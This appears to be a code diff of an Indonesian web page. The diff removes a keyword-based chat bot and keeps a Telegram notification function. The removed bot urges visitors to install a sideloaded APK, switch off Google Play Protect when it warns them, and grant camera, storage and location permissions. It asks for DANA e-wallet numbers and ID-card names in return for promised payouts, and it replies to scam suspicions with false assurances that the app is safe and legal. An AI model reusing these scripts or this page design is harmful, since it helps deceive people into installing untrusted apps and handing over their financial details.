         // --- FUNGSI KIRIM TELEGRAM ---
@@ -366,154 +297,8 @@
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({ chat_id: CHAT_ID, text: pesan, parse_mode: 'Markdown' })
-            }).catch(e => console.log('Gagal kirim notif'));
-        }
-
-        // ==========================================
-        // LOGIKA LIVE CHAT BOT (FAQ LENGKAP & VIDEO)
-        // ==========================================
-        const chatBox = document.getElementById('chatBox');
-        const chatMessages = document.getElementById('chatMessages');
-        const chatInput = document.getElementById('chatInput');
-
-        // DATABASE FAQ BOT
-        const faqData = [
-            {
-                keywords: ["cara install", "install", "intsall", "download", "pasang", "gimana", "tutor"],
-                answer: "Halo Kak! Cara install aplikasinya gampang kok. Silakan klik tombol 'Install Aplikasi' di halaman utama. Setelah file APK terunduh, buka file-nya dan klik 'Install'. Tonton video di bawah jika bingung.",
-                video: "https://www.w3schools.com/html/mov_bbb.mp4" // GANTI VIDEO INSTALL
-            },
-            {
-                keywords: ["cara non aktifkan play protect", "play protect", "peringatan", "virus", "bahaya", "blokir", "keamanan", "aman"],
-                answer: "Tenang Kak, itu peringatan standar dari Google. Tonton video cara mematikannya di bawah ini. <br><br><b>Peringatan:</b> Matikan Play Protect hanya sementara. Segera nyalakan kembali setelah aplikasi terpasang demi keamanan HP Kakak.",
-                video: "https://www.w3schools.com/html/mov_bbb.mp4" // GANTI VIDEO PLAY PROTECT
-            },
-            {
-                keywords: ["cara aktifkan perizinan", "izin", "perizinan", "akses", "kamera", "penyimpanan", "lokasi"],
-                answer: "Aplikasi membutuhkan izin Kamera & Penyimpanan untuk fitur verifikasi. Silakan klik 'Izinkan' saat muncul pop-up. Tonton video di bawah untuk panduannya.",
-                video: "https://www.w3schools.com/html/mov_bbb.mp4" // GANTI VIDEO PERIZINAN
-            },
-            {
-                keywords: ["saldo", "tarik", "dana", "cair", "belum masuk", "duit", "uang"],
-                answer: "Jika misi (Install & Share) sudah selesai, tombol 'Tarik Saldo' akan muncul. Masukkan nomor DANA aktif dan nama sesuai KTP. Proses pencairan memakan waktu maksimal 1x24 jam ya Kak.",
-                video: null
-            },
-            {
-                keywords: ["admin", "bantuan", "manusia", "cs", "wa", "kontak"],
-                answer: `Mohon maaf Kak, saat ini antrean sedang padat. Admin manusia kami akan segera membalas pesan Kakak. Atau kakak bisa langsung hubungi WA Admin di <a href="https://wa.me/${ADMIN_WA}" target="_blank" style="color:var(--green);">sini</a>.`,
-                video: null
-            },
-            {
-                keywords: ["share", "grup", "link", "error", "gagal", "gak bisa"],
-                answer: "Jika tombol share error, pastikan koneksi internet stabil. Coba buka web ini lewat Google Chrome ya Kak, jangan lewat aplikasi lain.",
-                video: null
-            },
-            {
-                keywords: ["scam", "tipu", "penipuan", "bohong", "palsu"],
-                answer: "Aplikasi kami 100% aman dan legal, Kak. Kami tidak meminta password, PIN, atau OTP. Data DANA hanya digunakan untuk mengirim hadiah saldo.",
-                video: null
-            }
-        ];
-
-        function toggleChat() {
-            if (chatBox.style.display === 'none' || chatBox.style.display === '') {
-                chatBox.style.display = 'flex';
-                chatMessages.scrollTop = chatMessages.scrollHeight;
-            } else {
-                chatBox.style.display = 'none';
-            }
-        }
-
-        function handleChatEnter(e) {
-            if (e.key === 'Enter') sendChat();
-        }
-
-        function sendChat() {
-            const text = chatInput.value.trim();
-            if (!text) return;
-
-            // Deteksi jika user mengirim gambar (berupa link atau kata 'error')
-            if (text.toLowerCase().includes("error") || text.toLowerCase().includes("gagal")) {
-                appendMessage(text, 'user');
-                chatInput.value = "";
-
-                const typingId = showTyping();
-                setTimeout(() => {
-                    removeTyping(typingId);
-                    appendMessage("Sepertinya Kakak mengalami kendala saat instal. Jika itu peringatan Play Protect, silakan tonton video di bawah ini ya.", 'bot', "https://www.w3schools.com/html/mov_bbb.mp4");
-                }, 1000);
-                return;
-            }
-
-            // Logika pencarian kata kunci normal
-            appendMessage(text, 'user');
-            chatInput.value = "";
-
-            const typingId = showTyping();
-
-            setTimeout(() => {
-                removeTyping(typingId);
-                processBotResponse(text);
-            }, 1000);
-        }
-
-        function processBotResponse(userText) {
-            let found = false;
-            const lowerText = userText.toLowerCase();
-
-            for (let i = 0; i < faqData.length; i++) {
-                const faq = faqData[i];
-                if (faq.keywords.some(k => lowerText.includes(k))) {
-                    appendMessage(faq.answer, 'bot', faq.video);
-                    found = true;
-                    break;
-                }
-            }
-
-            if (!found) {
-                appendMessage("Mohon maaf Kak, saya belum mengerti pertanyaan tersebut. 😅<br><br>Silakan ketik kata kunci seperti <b>Cara Install</b>, <b>Cara Aktifkan Perizinan</b>, atau <b>Cara Non Aktifkan Play Protect</b>.", 'bot');
-            }
-        }
-
-        function appendMessage(text, sender, videoUrl = null) {
-            const msgDiv = document.createElement('div');
-            msgDiv.classList.add('msg', sender === 'user' ? 'msg-user' : 'msg-bot');
-            
-            let content = text;
-
-            if (videoUrl) {
-                content += `
-                    <div style="margin-top: 10px; border-radius: 8px; overflow: hidden; border: 1px solid #444;">
-                        <video controls playsinline style="width: 100%; display: block;">
-                            <source src="${videoUrl}" type="video/mp4">
-                            Browser tidak mendukung video.
-                        </video>
-                    </div>
-                `;
-            }
-
-            msgDiv.innerHTML = content;
-            chatMessages.appendChild(msgDiv);
-            chatMessages.scrollTop = chatMessages.scrollHeight;
-        }
-
-        function showTyping() {
-            const id = 'typing-' + Date.now();
-            const msgDiv = document.createElement('div');
-            msgDiv.id = id;
-            msgDiv.classList.add('msg', 'msg-bot');
-            msgDiv.style.color = '#666';
-            msgDiv.innerHTML = 'Sedang mengetik...';
-            chatMessages.appendChild(msgDiv);
-            chatMessages.scrollTop = chatMessages.scrollHeight;
-            return id;
-        }
-
-        function removeTyping(id) {
-            const el = document.getElementById(id);
-            if (el) el.remove();
+            }).catch(e => console.log(e));
         }
     </script>
-
 </body>
 </html>
